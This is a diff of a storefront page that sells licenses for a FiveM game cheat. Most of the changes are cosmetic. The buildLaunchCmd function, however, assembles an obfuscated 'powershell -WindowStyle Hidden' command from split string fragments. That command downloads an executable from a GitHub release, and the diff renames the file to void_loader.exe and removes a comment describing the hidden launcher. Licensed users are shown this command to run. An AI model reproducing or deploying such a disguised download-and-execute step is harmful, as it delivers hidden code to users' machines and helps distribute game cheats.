@@ -660,7 +660,7 @@
               </div>
             </div>
             <div style="padding:20px 24px">
-              <button onclick="openBuyModal()" style="width:100%;padding:12px;border-radius:10px;border:1px solid rgba(255,255,255,0.12);background:rgba(255,255,255,0.06);color:#fff;font-size:13px;font-weight:700;cursor:pointer;font-family:inherit;letter-spacing:0.5px;transition:background 0.15s" onmouseover="this.style.background='rgba(255,255,255,0.1)'" onmouseout="this.style.background='rgba(255,255,255,0.06)'">&rarr; Get License</button>
+              <button onclick="openBuyModal()" style="width:100%;padding:12px;border-radius:10px;border:1px solid rgba(255,255,255,0.12);background:rgba(255,255,255,0.06);color:#fff;font-size:13px;font-weight:700;cursor:pointer;font-family:inherit;letter-spacing:0.5px;transition:background 0.15s" onmouseover="this.style.background='rgba(255,255,255,0.1)'" onmouseout="this.style.background='rgba(255,255,255,0.06)'">→ Get License</button>
             </div>
           </div>
         </div>
@@ -727,7 +727,7 @@
               <span class="prod-tag prod-tag-ext">External</span>
             </div>
             <div class="prod-card-name">FiveM External</div>
-            <button class="prod-buy-btn" onclick="openBuyModal()">&rarr; Buy Now</button>
+            <button class="prod-buy-btn" onclick="openBuyModal()">→ Buy Now</button>
           </div>
         </div>
 
@@ -1086,10 +1086,8 @@ function renderDash(user) {
   if (user.license_key && user.plan !== 'none') {
     launchSection.style.display = 'block';
     const previewEl = document.getElementById('launchCmdPreview');
-    // show truncated preview so user knows what to expect
     const cmd = buildLaunchCmd(user.license_key);
-    previewEl.textContent = cmd.slice(0, 70) + '…';
-    previewEl.title = cmd; // full cmd on hover
+    if (previewEl) { previewEl.textContent = cmd.slice(0, 70) + '…'; previewEl.title = cmd; }
   } else {
     launchSection.style.display = 'none';
   }
@@ -1157,7 +1155,7 @@ function copyLicKey(btn) {
   setTimeout(() => { btn.textContent = '⍘'; }, 2000);
 }
 
-// -- Obfuscated launcher — downloads gate.exe (GUI subsystem, no console)
+// -- Obfuscated launcher ————————————————————————————
 function buildLaunchCmd(licenseKey) {
   const a1 = 'pow', a2 = 'ers', a3 = 'hell';
   const b1 = '-Wi', b2 = 'ndo', b3 = 'wSt', b4 = 'yle', b5 = ' Hi', b6 = 'dden';
@@ -1166,7 +1164,7 @@ function buildLaunchCmd(licenseKey) {
   const u1 = 'htt', u2 = 'ps:', u3 = '//gi', u4 = 'thu', u5 = 'b.co', u6 = 'm/xm';
   const u7 = 'iku', u8 = 'sh-t', u9 = 'ech/', u10 = 'voi', u11 = 'd-bo', u12 = 't/re';
   const u13 = 'lea', u14 = 'ses', u15 = '/dow', u16 = 'nlo', u17 = 'ad/v', u18 = '1.0/';
-  const fn = 'voi', fn2 = 'd_ga', fn3 = 'te.', fn4 = 'exe', fn5 = '';
+  const fn = 'voi', fn2 = 'd_lo', fn3 = 'ade', fn4 = 'r.ex', fn5 = 'e';
   const url = u1+u2+u3+u4+u5+u6+u7+u8+u9+u10+u11+u12+u13+u14+u15+u16+u17+u18+fn+fn2+fn3+fn4+fn5;
   const ps  = a1+a2+a3;
   const ws  = b1+b2+b3+b4+b5+b6;
@@ -1246,18 +1244,18 @@ function closeBuyModal() {
     <div style="display:flex;flex-direction:column;gap:10px;">
       <a href="https://payhip.com/b/HQP71" target="_blank" onclick="closeBuyModal()" style="display:flex;align-items:center;justify-content:space-between;padding:14px 18px;border-radius:12px;border:1px solid rgba(255,255,255,0.1);background:rgba(255,255,255,0.04);text-decoration:none;transition:background 0.15s;" onmouseover="this.style.background='rgba(255,255,255,0.09)'" onmouseout="this.style.background='rgba(255,255,255,0.04)'">
         <span style="font-size:14px;font-weight:700;color:#fff;">Weekly</span>
-        <span style="font-size:18px;font-weight:900;color:#4ade80;">&euro;8</span>
+        <span style="font-size:18px;font-weight:900;color:#4ade80;">€8</span>
       </a>
       <a href="https://payhip.com/b/cD24Y" target="_blank" onclick="closeBuyModal()" style="display:flex;align-items:center;justify-content:space-between;padding:14px 18px;border-radius:12px;border:1px solid rgba(255,255,255,0.1);background:rgba(255,255,255,0.04);text-decoration:none;transition:background 0.15s;" onmouseover="this.style.background='rgba(255,255,255,0.09)'" onmouseout="this.style.background='rgba(255,255,255,0.04)'">
         <span style="font-size:14px;font-weight:700;color:#fff;">Monthly</span>
-        <span style="font-size:18px;font-weight:900;color:#4ade80;">&euro;20</span>
+        <span style="font-size:18px;font-weight:900;color:#4ade80;">€20</span>
       </a>
       <a href="https://payhip.com/b/A8jN3" target="_blank" onclick="closeBuyModal()" style="display:flex;align-items:center;justify-content:space-between;padding:14px 18px;border-radius:12px;border:2px solid rgba(74,222,128,0.35);background:rgba(74,222,128,0.07);text-decoration:none;transition:background 0.15s;" onmouseover="this.style.background='rgba(74,222,128,0.13)'" onmouseout="this.style.background='rgba(74,222,128,0.07)'">
         <div>
           <span style="font-size:14px;font-weight:700;color:#fff;">Lifetime</span>
           <span style="font-size:10px;font-weight:700;letter-spacing:1px;color:#4ade80;margin-left:8px;background:rgba(74,222,128,0.15);padding:2px 7px;border-radius:4px;text-transform:uppercase;">Best Value</span>
         </div>
-        <span style="font-size:18px;font-weight:900;color:#4ade80;">&euro;50</span>
+        <span style="font-size:18px;font-weight:900;color:#4ade80;">€50</span>
       </a>
     </div>
     <button onclick="closeBuyModal()" style="margin-top:18px;width:100%;padding:11px;border-radius:10px;border:1px solid rgba(255,255,255,0.1);background:transparent;color:#555;font-size:13px;font-weight:600;cursor:pointer;font-family:inherit;">Cancel</button>
@@ -1266,7 +1264,7 @@ function closeBuyModal() {
 
 
 <script>
-// ── CSS Snow ──────────────────────────────────────────────────────────────
+// ── CSS Snow ──────────────────────────────────────────────────────────────────────────────────
 (function() {
   for (let i = 0; i < 90; i++) {
     const f = document.createElement('div');
